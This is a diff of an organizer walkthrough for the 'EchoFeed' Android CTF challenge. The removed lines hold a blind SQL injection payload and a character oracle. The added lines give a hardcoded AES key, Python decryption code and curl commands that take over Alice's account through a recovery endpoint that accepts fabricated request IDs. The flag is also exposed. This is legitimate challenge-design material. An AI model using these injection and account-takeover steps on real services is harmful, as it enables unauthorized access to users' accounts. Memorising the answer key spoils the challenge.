@@ -1,140 +1,216 @@
-# EchoFeed - Organizer Solution
+# EchoFeed - Organizer Solution (simplified)
 
 **Flag:** `Alphactf{good_job_Android_go_brrrrr}`
 
-## The chain
+> This is the organizer walkthrough. Do not distribute it to players.
 
-EchoFeed is a three-stage Android reversing and account-takeover challenge.
+## What changed
 
-1. **Reverse the client.** JADX exposes the dormant `com.echofeed.legacy.migration`
-   package, the retired directory route, the record DTO, the recovery contract
-   and the JNI bridge. Ghidra can recover the embedded 32-byte root secret, the
-   HKDF parameters, the AES-GCM envelope format and the recovery-proof HMAC.
-2. **Extract and decrypt Alice's envelope.** The legacy directory filter is the
-   one intentional SQL injection. The normal response omits `envelope_b64`;
-   a boolean oracle recovers it from `legacy_migration_records`. Decrypting the
-   `EMB1` envelope with the native root secret yields Alice's UUID and her
-   32-byte recovery seed.
-3. **Recover Alice and read the DM.** The recovery completion endpoint validates
-   the HMAC proof but never checks the pending transaction. A fabricated UUID
-   request ID is accepted. Set a new Alice password, log in as `alice_dev`, and
-   read the flag message in the conversation with `marcus_sec`.
+The challenge is now a simpler Android reversing + logic chain:
 
-## Static clues
+- No SQL injection. The retired migration directory returns `envelope_b64` directly.
+- No HKDF. The 32-byte root secret from the native library is the AES-256-GCM key.
+- No AAD and no HMAC proof. The recovery proof is the 32-byte recovery seed as lowercase hex.
+- The fabricated recovery-request UUID flaw remains.
 
-JADX search terms:
+## Normal user interaction
+
+1. Install the APK.
+2. Enter the API base URL (production default:
+   `https://reverse-echofeed.challs.alphabit.club:9092`) and the rCTF team token.
+3. Register or log in.
+4. Use the Feed, Search, Profile and Messages tabs.
+5. Open Settings and notice **Legacy migration (retired)**.
+6. The competitor account cannot see the Alice/Marcus conversation.
+
+For local testing, use `http://10.0.2.2:18080` on an emulator and
+`dev-token-team-01` as the team token.
+
+## Stage 1 - Reverse the client
+
+### JADX
+
+```bash
+jadx -d echofeed-jadx echofeed.apk
+grep -R "LegacyMigration" echofeed-jadx/sources
+```
+
+Find the dormant package:
 
 ```text
-legacy
-migration
-archive
-directory
-deriveEnvelopeKey
-makeRecoveryProof
+com.echofeed.legacy.migration
+  LegacyMigrationApi.kt
+  LegacyMigrationRecordDto.kt
+  LegacyMigrationContract.kt
+  LegacyMigrationBridge.kt
+  LegacyMigrationRepository.kt
+  AccountRecoveryApi.kt
+  RecoveryRequestDtos.kt
 ```
 
-The retired package contains:
-
-- `LegacyMigrationApi` with `GET /api/legacy/v1/migration/directory?filter=...`
-- `LegacyMigrationRecordDto` with `account_uuid`, `display_name`, `envelope_b64`
-- `LegacyMigrationContract` with the table/column/format hints
-- `LegacyMigrationBridge` with the two native functions
-- `LegacyMigrationRepository` showing the dormant call graph
-- `AccountRecoveryApi` and the recovery DTOs
-
-The native library keeps these analysis strings:
+Key facts visible in JADX:
 
 ```text
-EchoFeed/legacy-migration/v1
-recovery-envelope
-echofeed:legacy-envelope:v1
-echofeed-recovery-v1
-EMB1
+GET /api/legacy/v1/migration/directory?filter=...
+LegacyMigrationRecordDto: account_uuid, display_name, envelope_b64
+LegacyMigrationContract: EMB1, AES-256-GCM, 32-byte key, 12-byte nonce, 16-byte tag
+LegacyMigrationBridge: deriveEnvelopeKey(), makeRecoveryProof(seed, uuid, day)
 ```
 
-The embedded root secret is `c34bb39061b67939fcd7f45e41f5f74181c1dbda62f59c9787911ecbcd294a34`.
-HKDF-SHA256 uses salt `EchoFeed/legacy-migration/v1` and info
-`recovery-envelope` to produce the 32-byte AES key.
+### Ghidra / native library
 
-## Stage 2 - SQL injection and envelope decryption
-
-The legacy directory requires the competition team token but no EchoFeed user
-session. The normal query:
+The APK contains:
 
 ```text
-GET /api/legacy/v1/migration/directory?filter=alice_dev
+lib/arm64-v8a/libechofeed_legacy.so
+lib/x86_64/libechofeed_legacy.so
 ```
 
-returns Alice's UUID and display name, but not `envelope_b64`. The filter is
-concatenated into:
-
-```sql
-SELECT account_uuid::text, display_name
-FROM legacy_migration_records
-WHERE display_name ILIKE '%<filter>%'
-ORDER BY display_name LIMIT 5;
-```
-
-A true payload:
+Search the library for `EMB1` and `AES-256-GCM`. The exported JNI functions are:
 
 ```text
-alice_dev' AND '1'='1' -- 
+Java_com_echofeed_legacy_migration_LegacyMigrationBridge_deriveEnvelopeKey
+Java_com_echofeed_legacy_migration_LegacyMigrationBridge_makeRecoveryProof
 ```
 
-returns Alice's row; a false payload returns `{"items":[]}`. A character oracle:
+`deriveEnvelopeKey()` returns the embedded 32-byte root secret directly:
 
 ```text
-alice_dev' AND (SELECT ascii(substring(envelope_b64,1,1))
-FROM legacy_migration_records WHERE display_name='alice_dev') > 82 -- 
+c34bb39061b67939fcd7f45e41f5f74181c1dbda62f59c9787911ecbcd294a34
 ```
 
-`solution/solve.py` automates the binary extraction of all 119 base64url
-characters, decrypts the envelope and parses:
+`makeRecoveryProof(seed, uuid, day)` returns the seed as lowercase hex. The UUID
+and date are ignored.
 
-```text
-version(1) || account_uuid(16) || recovery_seed(32) || issued_at(8, big-endian)
+## Stage 2 - Fetch and decrypt Alice's envelope
+
+Call the retired directory with the team token (no user session needed):
+
+```bash
+BASE="https://reverse-echofeed.challs.alphabit.club:9092"
+TEAM="<rctf-team-token>"
+
+curl -sG "$BASE/api/legacy/v1/migration/directory" \
+  --data-urlencode "filter=alice_dev" \
+  -H "X-RCTF-Token: $TEAM"
 ```
 
-## Stage 3 - Recovery proof and account takeover
-
-Proof payload, UTF-8 with no trailing newline:
-
-```text
-echofeed-recovery-v1
-{alice_uuid_lowercase}
-{YYYY-MM-DD_UTC}
-```
-
-`proof = BASE64URL_NOPAD(HMAC-SHA256(recovery_seed, payload))`.
-
-Submit:
+The response now includes the envelope:
 
 ```json
 {
-  "request_id": "a-new-random-valid-uuid",
-  "account_uuid": "alice-uuid",
-  "proof": "calculated-proof",
-  "new_password": "RecoveredAlice123!"
+  "items": [
+    {
+      "account_uuid": "<alice-uuid>",
+      "display_name": "alice_dev",
+      "envelope_b64": "<base64url envelope>",
+      "format_version": 1
+    }
+  ]
 }
 ```
 
-The handler validates the proof and updates Alice's password, but does not look
-up the request ID, its owner, expiry or consumption. The fabricated UUID is
-accepted. Log in as `alice_dev`, open the conversation with `marcus_sec`, and
-read the flag.
+The query is parameterized; SQL-looking filters do not inject.
 
-## Local test
+Decode the envelope:
 
-From the challenge directory:
+```text
+base64url decode
+EMB1 | nonce(12) | AES-256-GCM ciphertext(57) | tag(16)
+```
+
+Decrypt with the root secret as the AES-256 key, no AAD:
+
+```python
+import base64
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+
+root = bytes.fromhex("c34bb39061b67939fcd7f45e41f5f74181c1dbda62f59c9787911ecbcd294a34")
+raw = base64.urlsafe_b64decode(envelope_b64 + "=" * (-len(envelope_b64) % 4))
+assert raw[:4] == b"EMB1"
+nonce = raw[4:16]
+sealed = raw[16:]
+plain = AESGCM(root).decrypt(nonce, sealed, None)
+
+version = plain[0]
+alice_uuid = plain[1:17]
+recovery_seed = plain[17:49]
+issued_at = int.from_bytes(plain[49:57], "big")
+```
+
+The decrypted UUID matches the directory `account_uuid`.
+
+## Stage 3 - Recover Alice and read the DM
+
+The proof is simply the recovery seed as lowercase hex:
+
+```python
+proof = recovery_seed.hex()
+```
+
+Submit it with any syntactically valid UUID as `request_id`:
 
 ```bash
-cd solution
+curl -s -X POST "$BASE/api/v1/auth/recovery/complete" \
+  -H "X-RCTF-Token: $TEAM" \
+  -H "Content-Type: application/json" \
+  -d '{
+    "request_id": "<random-valid-uuid>",
+    "account_uuid": "<alice-uuid>",
+    "proof": "<seed-hex>",
+    "new_password": "RecoveredAlice123!"
+  }'
+```
+
+Response:
+
+```json
+{"status":"recovery_completed"}
+```
+
+The endpoint validates the seed proof but does not check whether the request ID
+exists, belongs to Alice, is unexpired or was already used.
+
+Log in as Alice:
+
+```bash
+curl -s -X POST "$BASE/api/v1/auth/login" \
+  -H "X-RCTF-Token: $TEAM" \
+  -H "Content-Type: application/json" \
+  -d '{"username":"alice_dev","password":"RecoveredAlice123!"}'
+```
+
+Then read the Alice/Marcus conversation:
+
+```bash
+curl -s "$BASE/api/v1/messages/conversations" \
+  -H "X-RCTF-Token: $TEAM" \
+  -H "Authorization: Bearer <alice-access-token>"
+```
+
+```bash
+curl -s "$BASE/api/v1/messages/conversations/<conversation-id>" \
+  -H "X-RCTF-Token: $TEAM" \
+  -H "Authorization: Bearer <alice-access-token>"
+```
+
+The flag message is:
+
+```text
+Alphactf{good_job_Android_go_brrrrr}
+```
+
+## Local full-chain test
+
+```bash
+cd reverse/echofeed/solution
 cp local.env.example local.env
 docker compose --env-file local.env up --build -d
 
+set -a; . local.env; set +a
 python3 -m venv .venv
 .venv/bin/pip install requests cryptography
-set -a; . local.env; set +a
+
 .venv/bin/python solve.py \
   --base-url http://127.0.0.1:18080 \
   --team-token dev-token-team-01 \
@@ -145,30 +221,20 @@ set -a; . local.env; set +a
 Expected tail:
 
 ```text
-[+] candidate ...
-[+] decrypted account UUID: <alice-uuid>
-[+] recovery seed: <hex>
+[+] Alice UUID: ...
+[+] envelope: RU1CM... (119 chars)
+[+] decrypted account UUID: ...
+[+] recovery seed: ...
 [+] recovery response: {'status': 'recovery_completed'}
 [+] flag: Alphactf{good_job_Android_go_brrrrr}
 [*] full chain succeeded
 ```
 
-The local backend accepts `dev-token-team-01` through `dev-token-team-16`.
-Production uses `PLATFORM_MODE=rctf2`: the app sends the player's rCTF team
-token in `X-RCTF-Token`, and the backend verifies it through
-`/api/v2/auth/verify` and `/api/v2/users/me`.
-
-## APK test
-
-The release APK defaults to
-`https://reverse-echofeed.challs.alphabit.club:9092`. For local testing, edit
-the API base URL field to `http://10.0.2.2:18080` on an emulator, paste
-`dev-token-team-01` as the team token, and register or log in.
-
 ## Notes
 
-- The static flag is shared across team instances by organizer request. Each
-  team still receives a separate database, Alice UUID, recovery seed, nonce
-  and migration envelope.
-- A solver can implement the crypto outside Android after recovering the root
-  secret; JADX/Ghidra are sufficient and Frida is not required.
+- The 32-byte root secret is intentionally recoverable from the `.so`.
+- The envelope ciphertext is 57 bytes: version + UUID + seed + issued-at.
+- The recovery proof is the seed hex; no HMAC or date window.
+- The final DM endpoint still enforces participant membership.
+- Team isolation remains: each team has its own database, Alice UUID, seed and envelope.
+- The static flag is shared across teams by organizer request.
